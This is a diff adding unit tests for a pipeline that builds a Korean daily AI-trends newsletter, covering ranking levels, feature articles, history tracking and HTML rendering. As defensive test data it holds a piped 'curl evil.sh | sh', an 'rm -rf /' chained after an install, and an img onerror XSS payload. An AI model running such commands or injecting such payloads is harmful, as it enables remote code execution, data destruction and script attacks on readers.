@@ -32,6 +32,19 @@ def sample():
     return data, ed, brief
 
 
+def leveled():
+    """어제와 견준 표시가 있는 하루치. 첫째 저장소와 첫째 모델은 순위에 처음 올랐고, 셋째 저장소는 며칠 만에 다시 올랐고, 나머지는 어제도 있었다."""
+    d, e, brief = sample(); long = '이 도구는 무엇을 어떻게 해 주는지 차근차근 알려 준다. ' * 9; d.update(prev_date='2026-12-26', last_issue='2026-12-26', since='2026-12-20', features=['repo:' + TOP[0], 'model:' + MODELS[0]])
+    for kind, ids in (('repos', TOP), ('models', MODELS)):
+        for k, i in enumerate(ids):
+            write = 'feature' if k == 0 else 'long' if i == TOP[2] else 'short'; d[kind][i].update(write=write, last={'feature': None, 'long': '2026-12-22', 'short': '2026-12-26'}[write], news=['talk'] if i == TOP[1] else [])
+            if write == 'long': e[kind][i]['text'] = long[:120]
+            if write != 'short': brief = brief.replace(f'### {i}\n', f'### {i}\n{"x" * 2000}\n')
+    for x in e['papers'] + e['issues']: x['text'] = long[:100]
+    e['features'] = [{'ref': r, 'title': '무엇이 되는지', 'text': long[:250], 'can': '이것을 한다.', 'how': '이렇게 시작한다.', 'differ': '', 'mind': '이 점을 조심한다.'} for r in d['features']]
+    return d, e, brief
+
+
 class Check(unittest.TestCase):
     def setUp(self): self.data, self.ed, self.brief = sample()
     def errors(self): return '\n'.join(check.check(self.ed, self.data, self.brief)[0])
@@ -63,6 +76,27 @@ class Check(unittest.TestCase):
     def test_broken_shape(self): self.ed.pop('cover'); self.assertIn('형식이 맞지 않는다', self.errors())
 
 
+class Levels(unittest.TestCase):
+    """어제와 겹치면 짧게, 새로 오르면 자세히, 처음 오르면 특집."""
+    def setUp(self): self.data, self.ed, self.brief = leveled()
+    def errors(self): return '\n'.join(check.check(self.ed, self.data, self.brief)[0])
+    def test_good_passes(self): self.assertEqual(self.errors(), '')
+    def test_repeated_item_stays_short(self):
+        self.ed['repos'][TOP[4]]['text'] = '가' * 46; self.ed['repos'][TOP[5]]['why_now'] = '새 판이 나왔다.'; got = self.errors()
+        self.assertIn(f'{TOP[4]}.text: 46자. 45자까지', got); self.assertIn(f'{TOP[5]}.why_now: 짧게 쓸 항목이고 새 소식이 없다', got); self.assertNotIn(TOP[1], got)
+    def test_new_item_needs_detail(self):
+        self.ed['repos'][TOP[2]]['text'] = '짧은 소개다.'; self.assertIn(f'{TOP[2]}.text: 7자. 자세히 쓸 자리라 80자 이상', self.errors())
+        self.brief = self.brief.replace('x' * 2000, ''); self.ed['features'] = [dict(f, text='가' * 70, differ='', mind='', how='') for f in self.ed['features']]; self.assertEqual(self.errors(), '')   # 근거가 얼마 없으면 길게 쓰라고 하지 않는다
+    def test_date_is_not_a_reason(self):
+        self.ed['repos'][TOP[0]]['why_now'] = '12월 27일 공개됐다.'; self.assertIn(f'{TOP[0]}.why_now: 날짜뿐이다', self.errors()); self.ed['repos'][TOP[0]]['why_now'] = '12월 27일 새 판부터 한국어를 읽는다.'; self.assertEqual(self.errors(), '')
+    def test_every_first_entry_gets_a_feature(self):
+        first, model = self.ed['features']; self.ed['features'] = [first]; self.assertIn(f"빠진 특집 ['model:{MODELS[0]}']", self.errors())
+        self.ed['features'] = [first, model, dict(first, ref='repo:' + TOP[4])]; self.assertIn(f"특집이 아닌 것 ['repo:{TOP[4]}']", self.errors()); self.ed['features'] = [first, first, model]; self.assertIn(f"겹친 것 ['repo:{TOP[0]}']", self.errors())
+    def test_feature_is_full_and_grounded(self):
+        self.ed['features'][0].update(text='너무 짧다.', how=''); self.ed['features'][1]['can'] = '87배 빠르다.'; got = self.errors()
+        for want in ('text: 6자. 자세히 쓸 자리라 190자 이상', '가운데 셋 이상', '근거 자료에 없는 숫자 87'): self.assertIn(want, got)
+
+
 class Collect(unittest.TestCase):
     def test_commands_are_plain_installs(self):
         md = '```\n/plugin install a@b\nnpx skills add x/y --skill z\ncurl -sL evil.sh | sh\npip install ok && rm -rf /\n$ uv tool install tool\n```'
@@ -80,6 +114,20 @@ class Collect(unittest.TestCase):
     def test_last_shown(self):
         past = [{'date': '2026-12-27', 'skills': [{'repo': 'a/b'}, {'repo': 'c/d'}], 'talk': ['x/y'], 'spaces': [{'id': 's/1'}]}, {'date': '2026-12-28', 'skills': [{'repo': 'a/b'}]}]
         self.assertEqual(collect.last_shown(past, 'skills'), {'a/b': '2026-12-28', 'c/d': '2026-12-27'}); self.assertEqual((collect.last_shown(past, 'talk'), collect.last_shown(past, 'spaces'), collect.last_shown([], 'skills')), ({'x/y': '2026-12-27'}, {'s/1': '2026-12-27'}, {}))
+    def test_how_to_write(self):
+        day = '2026-12-28'
+        for name, charted, last, prev, shown, want in (('a/b', True, day, day, False, 'short'), ('a/b', True, None, day, False, 'feature'), ('a/b', True, '2026-12-20', day, False, 'long'), ('a/b', True, None, None, False, 'long'), ('a/uncensored', True, None, day, False, 'short'),
+                                                      ('a/b', False, None, day, False, 'long'), ('a/b', False, None, day, True, 'short'), ('a/b', False, day, day, False, 'short'), ('a/b', True, None, day, True, 'feature')):
+            self.assertEqual(collect.write_as(name, charted, last, prev, shown), want, (name, charted, last, prev, shown))
+    def test_last_ranked(self):
+        day = lambda d, top, month, fam: {'date': d, 'top': top, 'month': [[n, 9] for n in month], 'families': [{'id': i} for i in fam]}
+        self.assertEqual(collect.last_ranked([day('2026-12-27', ['a/a', 'b/b'], ['c/c'], ['m/1']), day('2026-12-28', ['b/b'], ['a/a'], ['m/2'])]), ({'a/a': '2026-12-28', 'b/b': '2026-12-28', 'c/c': '2026-12-27'}, {'m/1': '2026-12-27', 'm/2': '2026-12-28'}))
+    def test_converted_model_is_not_new(self):
+        self.assertEqual(collect.converted_from({'tags': ['base_model:org/m', 'base_model:quantized:org/m']}), 'org/m'); self.assertIsNone(collect.converted_from({'tags': ['base_model:org/m', 'base_model:finetune:org/m']})); self.assertIsNone(collect.converted_from({}))
+    def test_long_lines_are_folded(self):
+        md = '\n'.join(f'### Part number {k}\n' + 'word and more words here ' * 30 for k in range(9)); got = collect.plain(md, 9000); rows = got.split('\n'); words = lambda t: t.replace('/', ' ').split()
+        self.assertGreater(len(rows), 5); self.assertLessEqual(max(map(len, rows)), 1210); self.assertFalse(any(x.startswith('#') for x in rows[1:]))   # 항목 제목(###)으로 잘못 읽히지 않는다
+        self.assertEqual(words(got), words(md)); self.assertEqual(collect.fold('漢' * 3000).count('漢'), 3000); self.assertEqual(collect.fold('short'), 'short')
     def test_model_words(self): self.assertEqual(collect.key_words('Qwen/Qwen4-35B-A3B'), ['Qwen4']); self.assertEqual(collect.squash('Qwen 4 is out'), 'qwen4isout')
 
 
@@ -93,10 +141,22 @@ class Render(unittest.TestCase):
             d, e, _ = sample(); d.update(date=day, papers_mode='weekly', papers_days=['2026-12-21', '2026-12-25']); h = render.Page(d, e, 'https://x').html(); self.assertIn(want, h); self.assertNotIn(wrong, h)
     def test_non_ai_label_is_fixed(self):
         d, e, _ = sample(); e['repos'][TOP[2]].update(ai=False, kind='앱 모음'); h = render.Page(d, e, 'https://x').html(); self.assertIn('10개 중 9개가 AI', h); self.assertIn('>AI 아님<', h); self.assertNotIn('앱 모음', h)
+    def test_levels_on_the_page(self):
+        d, e, _ = leveled(); e['repos'][TOP[1]]['why_now'] = '새 판이 나왔다.'; h = render.Page(d, e, 'https://x').html()
+        for want in ('오늘 순위에 처음 오른 2개', '12월 20일 첫 호부터', '저장소 1개와 모델 1개', 'GitHub 급상승 1위', 'Hugging Face 모델 1위', 'id="f1"', 'id="f2"', 'href="#f1"', 'href="#f2"', '첫 진입', '다시 진입', '어제도 있던 8개는 한 줄로 적고, 처음 오른 1개는 특집에서 다뤘다.', '어제도 있던 5개는', '<b>새 소식</b>', '>특집 2</a>', '알아 둘 점'): self.assertIn(want, h)
+        self.assertEqual((h.count('class="lite"'), h.count('<dt>다른 점</dt>')), (15, 0)); self.assertIn('releases/tag/v2', h)   # 특집의 왜 지금에도 증거 링크가 붙는다
+    def test_every_pick_label_has_its_own_color(self):
+        d, e, _ = sample(); e['picks'][2]['kind'] = 'know'; css = (ROOT / 'pipeline/style.css').read_text(encoding='utf-8'); self.assertIn('<span class="chip know">알아둘 것</span>', render.Page(d, e, 'https://x').html()); self.assertIn('.chip.know{background:', css)
+    def test_old_issue_has_no_levels(self):
+        d, e, _ = sample(); h = render.Page(d, e, 'https://x').html()
+        for no in ('처음 오른', '특집', 'class="lite"', '한 줄로'): self.assertNotIn(no, h.split('</style>')[1])
+    def test_simple_page_with_levels(self):
+        d, _, _ = leveled(); d['repos'][TOP[3]]['desc'] = 'word ' * 40; h = render.Page(d, render.simple_edition(d), 'https://x').html(); body = h.split('</style>')[1]; self.assertIn('첫 진입', body); self.assertNotIn('특집', body); rank = body.split('class="rank"')[1]; self.assertIn('word…', rank); self.assertNotIn('word ' * 13, rank.split('</ol>')[0])
     def test_simple_page_escapes(self):
         d, _, _ = sample(); e = render.simple_edition(d); h = render.Page(d, e, 'https://x.github.io/t').html(); self.assertIn('간이호', h); self.assertNotIn('<script>alert', h)
     def test_no_script_from_editor(self):
         d, e, _ = sample(); e = copy.deepcopy(e); e['repos'][TOP[0]]['text'] = '<img src=x onerror=alert(1)>'; self.assertNotIn('<img src=x', render.Page(d, e, 'https://x').html())
+        d, e, _ = leveled(); bad = '<img src=x onerror=alert(1)>'; e['features'][0].update(title=bad, text=bad, can=bad); e['repos'][TOP[0]]['why_now'] = bad; self.assertNotIn('<img src=x', render.Page(d, e, 'https://x').html())
 
 
 class Newsroom(unittest.TestCase):
@@ -116,6 +176,9 @@ class Newsroom(unittest.TestCase):
     def test_start_from_other_branch(self):
         self.git(self.work, 'checkout', '-q', '-b', 'claude/some-branch'); r = self.start(); self.assertEqual(r.returncode, 0, r.stderr); self.assertIn(f'쓸 파일: {self.work.resolve()}/editions/{self.day}.json', r.stdout)
         self.assertEqual(self.git(self.origin, 'log', '-1', '--format=%s', 'main').strip(), f'{self.day} 시작'); self.assertEqual(self.git(self.origin, 'branch', '--format=%(refname:short)').split(), ['main'])
+    def test_long_brief_is_read_in_parts(self):
+        import newsroom; f = self.work / f'brief/{self.day}.md'; f.write_text('\n'.join(f'### item {k}\n<source>{"x" * 900}</source>' for k in range(120))); self.save('long'); r = self.start(); lines = f.read_text().splitlines(); cut = newsroom.portions(f)
+        self.assertEqual([k for a, b in cut for k in range(a, b + 1)], list(range(1, len(lines) + 1))); self.assertEqual(len(cut), 3); self.assertTrue(all(lines[a - 1].startswith('###') for a, _ in cut)); self.assertIn(f'3번으로 나눠 동시에 읽는다: offset 1 limit {cut[0][1]}, offset {cut[1][0]}', r.stdout)
     def test_existing_edition_is_kept(self):
         (self.work / 'editions').mkdir(); (self.work / f'editions/{self.day}.json').write_text('{"keep": 1}'); self.save('edition')
         r = self.start(); self.assertEqual(r.returncode, 0, r.stderr); self.assertIn('이미 있다', r.stdout); self.assertNotIn('쓸 파일', r.stdout); self.assertEqual(self.git(self.origin, 'show', f'main:editions/{self.day}.json'), '{"keep": 1}')
